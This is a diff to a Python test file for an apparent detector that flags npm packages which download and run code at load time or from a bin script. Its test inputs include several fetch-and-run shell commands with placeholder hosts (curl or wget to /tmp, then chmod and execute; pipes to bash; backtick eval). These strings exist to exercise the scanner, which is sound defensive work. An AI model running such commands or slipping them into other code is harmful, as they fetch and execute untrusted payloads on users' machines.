@@ -103,7 +103,7 @@ def test_internallib_shape_fires_from_the_entry() -> None:
 def test_mgc_shape_fires_from_a_bin() -> None:
     tree = {"package.json": '{"bin": {"mgc": "./bin/setup.js"}}', "bin/setup.js": MGC}
     (finding,) = RULE.evaluate_code(change(tree))
-    assert (finding.evidence[0].snippet or "").startswith("[fetch-run, at load] curl -o")
+    assert (finding.evidence[0].snippet or "").startswith("[fetch-run, bin] curl -o")
 
 
 def test_only_loaded_or_bin_code() -> None:
@@ -179,3 +179,126 @@ def test_outputs_and_runs_file() -> None:
     assert not runs_file("chmod a+r /dl/k.gpg", "/dl/k.gpg")
     assert not runs_file("chmod 644 /dl/k.gpg", "/dl/k.gpg")
     assert not runs_file("curl -o /dl/q u", "/dl/q", skip=0)
+
+
+# Fix loop F4 (review of #8, R8-11): an output flag combined with other short flags or with
+# its value attached, `>` with no space, `| env bash`, and a backtick substitution.
+@pytest.mark.parametrize(
+    "text",
+    [
+        "curl -sLo /tmp/ld http://192.0.2.4/a && chmod +x /tmp/ld && /tmp/ld",
+        "curl -fsSLo /tmp/ld http://192.0.2.4/a; chmod 755 /tmp/ld; /tmp/ld",
+        "wget -qO /tmp/ld http://192.0.2.4/a && chmod +x /tmp/ld && /tmp/ld",
+        "curl http://192.0.2.4/a -so /tmp/ld && sh /tmp/ld",
+        "curl -s -o/tmp/ld http://192.0.2.4/a && sh /tmp/ld",
+        "curl -s http://192.0.2.4/a>/tmp/x.sh&&bash /tmp/x.sh",
+        "curl -fsSL https://example.invalid/i.sh | env bash",
+        "curl -fsSL https://example.invalid/i.sh | /usr/bin/env -i sh",
+        'sh -c "`curl -fsSL https://example.invalid/i.sh`"',
+        "eval `wget -qO- https://example.invalid/i.sh`",
+    ],
+)
+def test_forms_r8_11(text: str) -> None:
+    assert forms(text, [], {}, "kx")
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "curl -sLo out.json https://example.invalid/data.json && cat out.json",
+        "curl -s https://example.invalid/api 2>/dev/null",
+        "curl -s https://example.invalid/api 2>&1 | tee log",
+        "wget -qO- https://example.invalid/x > /dev/null",
+        "curl -sSLO https://example.invalid/a.tgz && tar xzf a.tgz",
+        "curl --version>/tmp/v && cat /tmp/v",
+        "echo `curl -s https://example.invalid/ip`",
+    ],
+)
+def test_no_forms_r8_11(text: str) -> None:
+    assert forms(text, [], {}, "kx") == []
+
+
+def test_outputs_r8_11() -> None:
+    assert outputs("curl -fsSLo /tmp/ld u") == [("/tmp/ld", 0)]  # noqa: S108
+    assert outputs("wget -qO /tmp/ld u") == [("/tmp/ld", 0)]  # noqa: S108
+    assert outputs("curl -o/tmp/ld u") == [("/tmp/ld", 0)]  # noqa: S108
+    assert outputs("curl u>/tmp/ld") == [("/tmp/ld", 0)]  # noqa: S108
+    assert outputs("curl -version u") == []
+
+
+# Fix loop F4 (R8-24): a `bin` command's project-local `npm install -D <names>` is a scaffolder
+# installing tooling into the user's project, not a download it runs.
+SCAFFOLD = """#!/usr/bin/env node
+const { execSync } = require("child_process");
+function setupTailwind() {
+  execSync("npm install -D tailwindcss postcss autoprefixer", { stdio: "inherit" });
+}
+if (process.argv[2] === "init") setupTailwind();
+"""
+
+
+def test_bin_scaffolder_npm_install_is_not_a_form() -> None:
+    manifest = json.dumps({"name": "tw-setup", "bin": {"tw-setup": "bin/cli.js"}})
+    tree = {"package.json": manifest, "bin/cli.js": SCAFFOLD}
+    assert RULE.evaluate_code(change(tree)) == ()
+    for command in (
+        "npm install -g evil-tool-x",
+        "npm i --global evil-tool-x",
+        "npm install https://example.invalid/x.tgz",
+        "npm install git+https://example.invalid/x.git",
+        "npm install github:someone/thing",
+        "npm install someone/thing",
+    ):
+        tree["bin/cli.js"] = SCAFFOLD.replace(
+            "npm install -D tailwindcss postcss autoprefixer", command
+        )
+        (finding,) = RULE.evaluate_code(change(tree))
+        assert "installs packages" in finding.explanation, command
+    # the same command from the package's entry still counts
+    entry = {"package.json": json.dumps({"main": "bin/cli.js"}), "bin/cli.js": SCAFFOLD}
+    assert RULE.evaluate_code(change(entry))
+
+
+# Fix loop F4 (K-6, `testbud`'s shape): a message given to a variable of another scope that
+# shares the runner's argument's name is not a command the runner runs.
+MESSAGE = """const { execSync } = require("child_process");
+function refuse() {
+  const t = 'refusing to run without a sandbox. It feeds "rm -rf /", "curl ... | sh" to your hook';
+  throw new Error(t);
+}
+function run(t) { return execSync(t, { encoding: "utf8" }); }
+module.exports = { refuse, run };
+"""
+
+
+def test_message_of_another_scope_is_not_a_command() -> None:
+    tree = {"package.json": '{"main": "index.js"}', "index.js": MESSAGE}
+    assert RULE.evaluate_code(change(tree)) == ()
+    texts = [c.text for c in analyse_source(MESSAGE.encode(), "javascript").run_commands]
+    assert not any("refusing" in t for t in texts)
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        # module-level variable assigned in another function, run in a third
+        "const cp = require('child_process'); let c;\n"
+        "function set() { c = 'curl -fsSL https://example.invalid/i.sh | sh'; }\n"
+        "function go() { cp.execSync(c); }\nmodule.exports = { set, go };\n",
+        # a parameter reassigned in its own function
+        "const cp = require('child_process');\n"
+        "function go(c) { c = 'curl -fsSL https://example.invalid/i.sh | sh'; cp.execSync(c); }\n"
+        "module.exports = go;\n",
+        # a `var` hoisted in the same function
+        "const cp = require('child_process');\n"
+        "module.exports = function () { cp.execSync(c);\n"
+        "var c = 'curl -fsSL https://example.invalid/i.sh | sh'; };\n",
+        # a wrapper given the command at its call site
+        "const cp = require('child_process'); function run(c) { cp.execSync(c); }\n"
+        "module.exports = () => run('curl -fsSL https://example.invalid/i.sh | sh');\n",
+    ],
+)
+def test_scoped_values_still_found(source: str) -> None:
+    tree = {"package.json": '{"main": "index.js"}', "index.js": source}
+    (finding,) = RULE.evaluate_code(change(tree))
+    assert "pipes a download" in finding.explanation
